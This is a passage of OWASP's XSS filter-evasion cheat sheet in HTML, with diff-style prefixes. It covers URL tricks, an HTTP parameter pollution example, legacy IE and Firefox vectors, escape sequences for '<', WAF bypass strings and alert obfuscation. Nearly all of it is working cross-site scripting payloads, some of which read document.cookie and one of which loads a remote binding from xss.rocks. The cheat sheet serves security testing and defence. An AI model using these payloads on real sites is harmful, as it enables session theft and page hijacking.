+<pre><code class="language-html">&lt;A HREF=&quot;//www.google.com/&quot;&gt;XSS&lt;/A&gt;
+</code></pre>
+<h4 id="removing-cnames">Removing CNAMEs</h4>
+<p>When combined with the above URL, removing <code>www.</code> will save an additional 4 bytes for a total byte savings of 9 for servers that have set this up properly:</p>
+<pre><code class="language-html">&lt;A HREF=&quot;http://google.com/&quot;&gt;XSS&lt;/A&gt;
+</code></pre>
+<p>Extra dot for absolute DNS:</p>
+<pre><code class="language-html">&lt;A HREF=&quot;http://www.google.com./&quot;&gt;XSS&lt;/A&gt;
+</code></pre>
+<h4 id="javascript-link-location">JavaScript Link Location</h4>
+<pre><code class="language-html">&lt;A HREF=&quot;javascript:document.location='http://www.google.com/'&quot;&gt;XSS&lt;/A&gt;
+</code></pre>
+<h4 id="content-replace-as-attack-vector">Content Replace as Attack Vector</h4>
+<!-- markdownlint-disable MD010-->
+<p>Assuming <code>http://www.google.com/</code> is programmatically replaced with nothing. A similar attack vector has been used against several separate real world XSS filters by using the conversion filter itself (here is an example) to help create the attack vector <code>java&amp;\#x09;script:</code> was converted into <code>java    script:</code>, which renders in IE:</p>
+<!-- markdownlint-enable MD010-->
+
+<pre><code class="language-html">&lt;A HREF=&quot;http://www.google.com/ogle.com/&quot;&gt;XSS&lt;/A&gt;
+</code></pre>
+<h3 id="assisting-xss-with-http-parameter-pollution">Assisting XSS with HTTP Parameter Pollution</h3>
+<p>If a content sharing flow on a web site is implemented as shown below, this attack will work. There is a <code>Content</code> page which includes some content provided by users and this page also includes a link to <code>Share</code> page which enables a user choose their favorite social sharing platform to share it on. Developers HTML encoded the <code>title</code> parameter in the <code>Content</code> page to prevent against XSS but for some reasons they didn't URL encoded this parameter to prevent from HTTP Parameter Pollution. Finally they decide that since <code>content_type</code>'s value is a constant and will always be integer, they didn't encode or validate the <code>content_type</code> in the <code>Share</code> page.</p>
+<h4 id="content-page-source-code">Content Page Source Code</h4>
+<pre><code class="language-html">a href=&quot;/Share?content_type=1&amp;title=&lt;%=Encode.forHtmlAttribute(untrusted content title)%&gt;&quot;&gt;Share&lt;/a&gt;
+</code></pre>
+<h4 id="share-page-source-code">Share Page Source Code</h4>
+<pre><code class="language-js">&lt;script&gt;
+var contentType = &lt;%=Request.getParameter(&quot;content_type&quot;)%&gt;;
+var title = &quot;&lt;%=Encode.forJavaScript(request.getParameter(&quot;title&quot;))%&gt;&quot;;
+...
+//some user agreement and sending to server logic might be here
+...
+&lt;/script&gt;
+</code></pre>
+<h4 id="content-page-output">Content Page Output</h4>
+<p>If attacker set the untrusted content title as <code>This is a regular title&amp;content_type=1;alert(1)</code> the link in <code>Content</code> page would be this:</p>
+<pre><code class="language-html">&lt;a href=&quot;/share?content_type=1&amp;title=This is a regular title&amp;amp;content_type=1;alert(1)&quot;&gt;Share&lt;/a&gt;
+</code></pre>
+<h4 id="share-page-output">Share Page Output</h4>
+<p>And in share page output could be this:</p>
+<pre><code class="language-js">&lt;script&gt;
+var contentType = 1; alert(1);
+var title = &quot;This is a regular title&quot;;
+…
+//some user agreement and sending to server logic might be here
+…
+&lt;/script&gt;
+</code></pre>
+<p>As a result, in this example the main flaw is trusting the content_type in the <code>Share</code> page without proper encoding or validation. HTTP Parameter Pollution could increase impact of the XSS flaw by promoting it from a reflected XSS to a stored XSS.</p>
+<h2 id="legacy-browser-vectors">Legacy Browser Vectors</h2>
+<p>These historical examples rely on features of older Internet Explorer/Trident or Firefox/Gecko engines and document modes. They should not be assumed to work in current mainstream browsers. Microsoft Edge can still use the Trident engine for configured legacy sites in <a href="https://learn.microsoft.com/en-us/deployedge/edge-ie-mode">IE mode</a>, but support for any individual example depends on its document mode and configuration. Modern applications should use the defensive guidance in the <a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html">Cross Site Scripting Prevention Cheat Sheet</a>.</p>
+<p>Microsoft documents legacy <a href="https://learn.microsoft.com/en-us/openspecs/ie_standards/ms-html401e/3c2d4dc2-2b1d-4673-ab29-faae5d6ca314">DYNSRC image attributes</a>, <a href="https://learn.microsoft.com/en-us/openspecs/ie_standards/ms-css21e/817246d7-d470-4401-871a-41b97a844d7e">CSS expressions</a>, <a href="https://learn.microsoft.com/en-us/previous-versions/windows/internet-explorer/ie-developer/platform-apis/ff975596%28v%3Dvs.85%29">HTML Component behaviors</a>, <a href="https://learn.microsoft.com/en-us/previous-versions/windows/desktop/ms766512%28v%3Dvs.85%29">XML data islands</a>, and <a href="https://learn.microsoft.com/en-us/previous-versions/windows/internet-explorer/ie-developer/platform-apis/ms533611%28v%3Dvs.85%29">HTML+TIME</a>. Mozilla documents the <a href="https://developer.mozilla.org/en-US/docs/Mozilla/Firefox/Releases/67">Firefox 67 restriction of <code>-moz-binding</code></a>.</p>
+<h3 id="internet-explorer-and-trident">Internet Explorer and Trident</h3>
+<h4 id="half-open-htmljavascript-xss-vector">Half Open HTML/JavaScript XSS Vector</h4>
+<p>Reported for the old IE/Trident HTML parser; the incomplete image tag relies on following markup to close it.</p>
+<pre><code class="language-html">&lt;IMG SRC=&quot;`&lt;javascript:alert&gt;`('XSS')&quot;
+</code></pre>
+<h4 id="img-dynsrc">IMG Dynsrc</h4>
+<p>The deprecated <code>DYNSRC</code> image attribute was introduced by IE; the JavaScript URL illustrates a historical IE vector.</p>
+<pre><code class="language-html">&lt;IMG DYNSRC=&quot;javascript:alert('XSS')&quot;&gt;
+</code></pre>
+<h4 id="list-style-image">List-style-image</h4>
+<p>Only old IE ran a <code>javascript:</code> URL set as a list bullet image.</p>
+<pre><code class="language-html">&lt;STYLE&gt;li {list-style-image: url(&quot;javascript:alert('XSS')&quot;);}&lt;/STYLE&gt;&lt;UL&gt;&lt;LI&gt;XSS&lt;/br&gt;
+</code></pre>
+<h4 id="vbscript-in-an-image">VBscript in an Image</h4>
+<p>IE-era <code>vbscript:</code> URL handling is not supported as an ordinary feature of modern browsers.</p>
+<pre><code class="language-html">&lt;IMG SRC='vbscript:msgbox(&quot;XSS&quot;)'&gt;
+</code></pre>
+<h4 id="style-tags-that-breaks-up-javascript-for-xss">STYLE Tags that Breaks Up JavaScript for XSS</h4>
+<p>Old IE ran this escaped <code>@import</code> URL, sometimes in an endless loop of alerts.</p>
+<pre><code class="language-html">&lt;STYLE&gt;@im\port'\ja\vasc\ript:alert(&quot;XSS&quot;)';&lt;/STYLE&gt;
+</code></pre>
+<h4 id="style-attribute-that-breaks-up-an-expression">STYLE Attribute that Breaks Up an Expression</h4>
+<p>Obfuscation of the proprietary CSS <code>expression()</code> syntax used in old IE document modes.</p>
+<pre><code class="language-html">&lt;IMG STYLE=&quot;xss:expr/*XSS*/ession(alert('XSS'))&quot;&gt;
+</code></pre>
+<p>(Created by Roman Ivanov)</p>
+<h4 id="img-style-with-expressions">IMG STYLE with Expressions</h4>
+<p>An obfuscated CSS <code>expression()</code> variant that could send old IE into a loop of alerts.</p>
+<pre><code class="language-html">exp/*&lt;A STYLE='no\xss:noxss(&quot;*//*&quot;);
+xss:ex/*XSS*//*/*/pression(alert(&quot;XSS&quot;))'&gt;
+</code></pre>
+<h4 id="anonymous-html-with-style-attribute">Anonymous HTML with STYLE Attribute</h4>
+<p>Old IE parsed proprietary CSS expressions on unknown HTML element names.</p>
+<pre><code class="language-html">&lt;XSS STYLE=&quot;xss:expression(alert('XSS'))&quot;&gt;
+</code></pre>
+<h4 id="local-htc-file">Local htc File</h4>
+<p>Old IE supported <code>behavior:</code> references to HTML Component (<code>.htc</code>) files; behavior depends on the referenced component.</p>
+<pre><code class="language-html">&lt;XSS STYLE=&quot;behavior: url(xss.htc);&quot;&gt;
+</code></pre>
+<h4 id="div-background-image-plus-extra-characters">DIV Background-image Plus Extra Characters</h4>
+<p>Old IE accepted extra characters, such as spaces, control characters, and quotes, between <code>url(</code> and the <code>javascript:</code> URL, which helped slip past filters.</p>
+<pre><code class="language-html">&lt;DIV STYLE=&quot;background-image: url(javascript:alert('XSS'))&quot;&gt;
+</code></pre>
+<h4 id="div-expression">DIV Expression</h4>
+<p>An example of proprietary CSS <code>expression()</code> syntax in older IE document modes.</p>
+<pre><code class="language-html">&lt;DIV STYLE=&quot;width: expression(alert('XSS'));&quot;&gt;
+</code></pre>
+<h4 id="downlevel-hidden-block">Downlevel-Hidden Block</h4>
+<p>IE conditional comments were interpreted in older Trident document modes.</p>
+<pre><code class="language-js">&lt;!--[if gte IE 4]&gt;
+&lt;SCRIPT&gt;alert('XSS');&lt;/SCRIPT&gt;
+&lt;![endif]--&gt;
+</code></pre>
+<h4 id="base-tag-historical-ie-behavior">BASE Tag (historical IE behavior)</h4>
+<p>In some configurations, old IE resolved relative image paths, like <code>images/image.jpg</code>, against a <code>javascript:</code> base URL. The <code>//</code> comments out the rest of the path.</p>
+<pre><code class="language-html">&lt;BASE HREF=&quot;javascript:alert('XSS');//&quot;&gt;
+</code></pre>
+<h4 id="xml-data-island-with-cdata-obfuscation">XML Data Island with CDATA Obfuscation</h4>
+<p>IE-era XML data islands could expose HTML through proprietary data-binding attributes.</p>
+<pre><code class="language-html">&lt;XML ID=&quot;xss&quot;&gt;&lt;I&gt;&lt;B&gt;&lt;IMG SRC=&quot;javas&lt;!-- --&gt;cript:alert('XSS')&quot;&gt;&lt;/B&gt;&lt;/I&gt;&lt;/XML&gt;
+&lt;SPAN DATASRC=&quot;#xss&quot; DATAFLD=&quot;B&quot; DATAFORMATAS=&quot;HTML&quot;&gt;&lt;/SPAN&gt;
+</code></pre>
+<h4 id="locally-hosted-xml-with-embedded-javascript-that-is-generated-using-an-xml-data-island">Locally hosted XML with embedded JavaScript that is generated using an XML data island</h4>
+<p>A related IE XML data-island example using a same-server XML source.</p>
+<pre><code class="language-html">&lt;XML SRC=&quot;xsstest.xml&quot; ID=I&gt;&lt;/XML&gt;
+&lt;SPAN DATASRC=#I DATAFLD=C DATAFORMATAS=HTML&gt;&lt;/SPAN&gt;
+</code></pre>
+<h4 id="htmltime-in-xml">HTML+TIME in XML</h4>
+<p>The IE-specific HTML+TIME behavior and namespace are obsolete.</p>
+<pre><code class="language-html">&lt;HTML&gt;&lt;BODY&gt;
+&lt;?xml:namespace prefix=&quot;t&quot; ns=&quot;urn:schemas-microsoft-com:time&quot;&gt;
+&lt;?import namespace=&quot;t&quot; implementation=&quot;#default#time2&quot;&gt;
+&lt;t:set attributeName=&quot;innerHTML&quot; to=&quot;XSS&lt;SCRIPT DEFER&gt;alert(&quot;XSS&quot;)&lt;/SCRIPT&gt;&quot;&gt;
+&lt;/BODY&gt;&lt;/HTML&gt;
+</code></pre>
+<!-- textlint-disable terminology -->
+<p>(This is how Grey Magic hacked Hotmail and Yahoo!)</p>
+<!-- textlint-enable terminology -->
+
+<h3 id="older-firefox-and-gecko">Older Firefox and Gecko</h3>
+<h4 id="css-moz-binding-in-older-firefoxgecko">CSS -moz-binding in older Firefox/Gecko</h4>
+<p>This historical XBL binding technique relied on older Gecko. Firefox 67 restricted <code>-moz-binding</code> to privileged browser and user-agent style sheets.</p>
+<pre><code class="language-html">&lt;STYLE&gt;BODY{-moz-binding:url(&quot;http://xss.rocks/xssmoz.xml#xss&quot;)}&lt;/STYLE&gt;
+</code></pre>
+<h2 id="character-escape-sequences">Character Escape Sequences</h2>
+<p>Here are all the possible combinations of the character <code>\&lt;</code> in HTML and JavaScript. Most of these won't render out of the box, but many of them can get rendered in certain circumstances as seen above.</p>
+<ul>
+<li><code>&lt;</code></li>
+<li><code>%3C</code></li>
+<li><code>&amp;lt</code></li>
+<li><code>&amp;lt;</code></li>
+<li><code>&amp;LT</code></li>
+<li><code>&amp;LT;</code></li>
+<li><code>&amp;#60;</code></li>
+<li><code>&amp;#060;</code></li>
+<li><code>&amp;#0060;</code></li>
+<li><code>&amp;#00060;</code></li>
+<li><code>&amp;#000060;</code></li>
+<li><code>&amp;#0000060;</code></li>
+<li><code>&amp;#60;</code></li>
+<li><code>&amp;#060;</code></li>
+<li><code>&amp;#0060;</code></li>
+<li><code>&amp;#00060;</code></li>
+<li><code>&amp;#000060;</code></li>
+<li><code>&amp;#0000060;</code></li>
+<li><code>&amp;#x3c;</code></li>
+<li><code>&amp;#x03c;</code></li>
+<li><code>&amp;#x003c;</code></li>
+<li><code>&amp;#x0003c;</code></li>
+<li><code>&amp;#x00003c;</code></li>
+<li><code>&amp;#x000003c;</code></li>
+<li><code>&amp;#x3c;</code></li>
+<li><code>&amp;#x03c;</code></li>
+<li><code>&amp;#x003c;</code></li>
+<li><code>&amp;#x0003c;</code></li>
+<li><code>&amp;#x00003c;</code></li>
+<li><code>&amp;#x000003c;</code></li>
+<li><code>&amp;#X3c;</code></li>
+<li><code>&amp;#X03c;</code></li>
+<li><code>&amp;#X003c;</code></li>
+<li><code>&amp;#X0003c;</code></li>
+<li><code>&amp;#X00003c;</code></li>
+<li><code>&amp;#X000003c;</code></li>
+<li><code>&amp;#X3c;</code></li>
+<li><code>&amp;#X03c;</code></li>
+<li><code>&amp;#X003c;</code></li>
+<li><code>&amp;#X0003c;</code></li>
+<li><code>&amp;#X00003c;</code></li>
+<li><code>&amp;#X000003c;</code></li>
+<li><code>&amp;#x3C;</code></li>
+<li><code>&amp;#x03C;</code></li>
+<li><code>&amp;#x003C;</code></li>
+<li><code>&amp;#x0003C;</code></li>
+<li><code>&amp;#x00003C;</code></li>
+<li><code>&amp;#x000003C;</code></li>
+<li><code>&amp;#x3C;</code></li>
+<li><code>&amp;#x03C;</code></li>
+<li><code>&amp;#x003C;</code></li>
+<li><code>&amp;#x0003C;</code></li>
+<li><code>&amp;#x00003C;</code></li>
+<li><code>&amp;#x000003C;</code></li>
+<li><code>&amp;#X3C;</code></li>
+<li><code>&amp;#X03C;</code></li>
+<li><code>&amp;#X003C;</code></li>
+<li><code>&amp;#X0003C;</code></li>
+<li><code>&amp;#X00003C;</code></li>
+<li><code>&amp;#X000003C;</code></li>
+<li><code>&amp;#X3C;</code></li>
+<li><code>&amp;#X03C;</code></li>
+<li><code>&amp;#X003C;</code></li>
+<li><code>&amp;#X0003C;</code></li>
+<li><code>&amp;#X00003C;</code></li>
+<li><code>&amp;#X000003C;</code></li>
+<li><code>\x3c</code></li>
+<li><code>\x3C</code></li>
+<li><code>\u003c</code></li>
+<li><code>\u003C</code></li>
+</ul>
+<h2 id="methods-to-bypass-waf-cross-site-scripting">Methods to Bypass WAF – Cross-Site Scripting</h2>
+<h3 id="general-issues">General issues</h3>
+<h4 id="stored-xss">Stored XSS</h4>
+<p>If an attacker managed to push XSS through the filter, WAF wouldn't be able to prevent the attack conduction.</p>
+<h4 id="reflected-xss-in-javascript">Reflected XSS in JavaScript</h4>
+<p>Example:</p>
+<pre><code class="language-js">&lt;script&gt; ... setTimeout(\\&quot;writetitle()\\&quot;,$\_GET\[xss\]) ... &lt;/script&gt;
+</code></pre>
+<p>Exploitation:</p>
+<pre><code class="language-js">/?xss=500); alert(document.cookie);//
+</code></pre>
+<h4 id="dom-based-xss">DOM-based XSS</h4>
+<p>Example:</p>
+<pre><code class="language-js">&lt;script&gt; ... eval($\_GET\[xss\]); ... &lt;/script&gt;
+</code></pre>
+<p>Exploitation:</p>
+<pre><code class="language-js">/?xss=document.cookie
+</code></pre>
+<h4 id="xss-via-request-redirection">XSS via request Redirection</h4>
+<p>Vulnerable code:</p>
+<pre><code class="language-js">...
+header('Location: '.$_GET['param']);
+...
+</code></pre>
+<p>As well as:</p>
+<pre><code class="language-js">...
+header('Refresh: 0; URL='.$_GET['param']);
+...
+</code></pre>
+<p>This request will not pass through the WAF:</p>
+<pre><code class="language-html">/?param=&lt;javascript:alert(document.cookie&gt;)
+</code></pre>
+<p>This request will pass through the WAF and an XSS attack will be conducted in certain browsers:</p>
+<pre><code class="language-html">/?param=&lt;data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4=
+</code></pre>
+<h3 id="waf-bypass-strings-for-xss">WAF ByPass Strings for XSS</h3>
+<!-- markdownlint-disable MD038-->
+<ul>
+<li><code>&lt;Img src = x onerror = "javascript: window.onerror = alert; throw XSS"&gt;</code></li>
+<li><code>&lt;Video&gt; &lt;source onerror = "javascript: alert (XSS)"&gt;</code></li>
+<li><code>&lt;Input value = "XSS" type = text&gt;</code></li>
+<li><code>&lt;applet code="javascript:confirm(document.cookie);"&gt;</code></li>
+<li><code>&lt;isindex x="javascript:" onmouseover="alert(XSS)"&gt;</code></li>
+<li><code>"&gt;&lt;/SCRIPT&gt;"&gt;'&gt;&lt;SCRIPT&gt;alert(String.fromCharCode(88,83,83))&lt;/SCRIPT&gt;</code></li>
+<li><code>"&gt;&lt;img src="x:x" onerror="alert(XSS)"&gt;</code></li>
+<li><code>"&gt;&lt;iframe src="javascript:alert(XSS)"&gt;</code></li>
+<li><code>&lt;object data="javascript:alert(XSS)"&gt;</code></li>
+<li><code>&lt;isindex type=image src=1 onerror=alert(XSS)&gt;</code></li>
+<li><code>&lt;img src=x:alert(alt) onerror=eval(src) alt=0&gt;</code></li>
+<li><code>&lt;img  src="x:gif" onerror="window['al\u0065rt'](0)"&gt;&lt;/img&gt;</code></li>
+<li><code>&lt;iframe/src="data:text/html,&lt;svg onload=alert(1)&gt;"&gt;</code></li>
+<li><code>&lt;meta content="&amp;NewLine; 1 &amp;NewLine;; JAVASCRIPT&amp;colon; alert(1)" http-equiv="refresh"/&gt;</code></li>
+</ul>
+<pre><code class="language-html">&lt;svg&gt;&lt;script xlink:href=data&amp;colon;,window.open('https://www.google.com/')&gt;&lt;/script
+</code></pre>
+<ul>
+<li><code>&lt;meta http-equiv="refresh" content="0;url=javascript:confirm(1)"&gt;</code></li>
+<li><code>&lt;iframe src=javascript&amp;colon;alert&amp;lpar;document&amp;period;location&amp;rpar;&gt;</code></li>
+<li><code>&lt;form&gt;&lt;a href="javascript:\u0061lert(1)"&gt;X</code></li>
+<li><code>&lt;/script&gt;&lt;img/*%00/src="worksinchrome&amp;colon;prompt(1)"/%00*/onerror='eval(src)'&gt;</code></li>
+<li><code>&lt;style&gt;//*{x:expression(alert(/xss/))}//&lt;style&gt;&lt;/style&gt;</code></li>
+</ul>
+<p>On Mouse Over​:</p>
+<ul>
+<li><code>&lt;img src="/" =_=" title="onerror='prompt(1)'"&gt;</code></li>
+<li><code>&lt;a aa aaa aaaa aaaaa aaaaaa aaaaaaa aaaaaaaa aaaaaaaaa aaaaaaaaaa href=j&amp;#97v&amp;#97script:&amp;#97lert(1)&gt;ClickMe</code></li>
+</ul>
+<pre><code class="language-html">&lt;script x&gt; alert(1) &lt;/script 1=2
+</code></pre>
+<ul>
+<li><code>&lt;form&gt;&lt;button formaction=javascript&amp;colon;alert(1)&gt;CLICKME</code></li>
+<li><code>&lt;input/onmouseover="javaSCRIPT&amp;colon;confirm&amp;lpar;1&amp;rpar;"</code></li>
+<li><code>&lt;iframe src="data:text/html,%3C%73%63%72%69%70%74%3E%61%6C%65%72%74%28%31%29%3C%2F%73%63%72%69%70%74%3E"&gt;&lt;/iframe&gt;</code></li>
+<li><code>&lt;OBJECT CLASSID="clsid:333C7BC4-460F-11D0-BC04-0080C7055A83"&gt;&lt;PARAM NAME="DataURL" VALUE="javascript:alert(1)"&gt;&lt;/OBJECT&gt;</code></li>
+</ul>
+<!-- markdownlint-enable MD038-->
+
+<h3 id="filter-bypass-alert-obfuscation">Filter Bypass Alert Obfuscation</h3>
+<ul>
+<li><code>(alert)(1)</code></li>
+<li><code>a=alert,a(1)</code></li>
+<li><code>[1].find(alert)</code></li>
+<li><code>top["al"+"ert"](1)</code></li>
+<li><code>top[/al/.source+/ert/.source](1)</code></li>
+<li><code>al\u0065rt(1)</code></li>
+<li><code>top['al\145rt'](1)</code></li>
+<li><code>top['al\x65rt'](1)</code></li>
+<li><code>top[8680439..toString(30)](1)</code></li>
+<li><code>alert?.()</code></li>
+<li><code>(alert())</code></li>
+</ul>
+<p>The payload should include leading and trailing backticks:</p>
+<pre><code class="language-js">&amp;#96;`${alert``}`&amp;#96;
+</code></pre>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://developer.mozilla.org/en-US/docs/Web/Security/Attacks/XSS">MDN: Cross-Site Scripting (XSS)</a></li>
+<li><a href="https://cwe.mitre.org/data/definitions/79.html">CWE-79: Improper Neutralization of Input During Web Page Generation</a></li>
+<li><a href="https://portswigger.net/web-security/cross-site-scripting/cheat-sheet">PortSwigger: Cross-Site Scripting (XSS) Cheat Sheet</a></li>
+</ul><hr><small>From github.com/OWASP/CheatSheetSeries, CC BY-SA 4.0. Converted to HTML; images removed.</small>
